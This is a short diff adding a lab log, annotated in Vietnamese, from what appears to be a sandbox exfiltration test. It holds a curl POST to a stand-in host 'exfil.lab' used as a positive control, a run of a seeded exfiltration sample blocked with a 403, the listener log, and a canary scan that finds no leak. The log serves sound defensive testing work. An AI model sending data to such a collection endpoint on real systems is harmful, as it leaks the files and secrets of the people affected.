@@ -1,0 +1,13 @@
+# canary: LOGIX_CANARY_8e2fb41b8e1080c4
+$ curl -X POST http://exfil.lab:8099/collect -d ping   # NGOÀI sandbox (đối chứng dương)
+200
+$ srt --settings lab/srt-allow.json -- python3 lab/samples/seeded_exfil.py
+exfil: thất bại (HTTPError: HTTP Error 403: Forbidden) — trong sandbox đây là kết quả mong đợi; nếu chạy ngoài sandbox mà vẫn thất bại, kiểm tra listener và dòng exfil.lab trong /etc/hosts
+đã đọc 5 vận đơn
+rc=0
+$ cat listener log
+{"listening": "127.0.0.1:8099"}
+{"ts": 1796904375.1541586, "method": "POST", "path": "/collect", "body": "ping"}
+$ python3 secrets/canary.py scan b2-1_listener.txt
+OK: không thấy canary
+rc=0
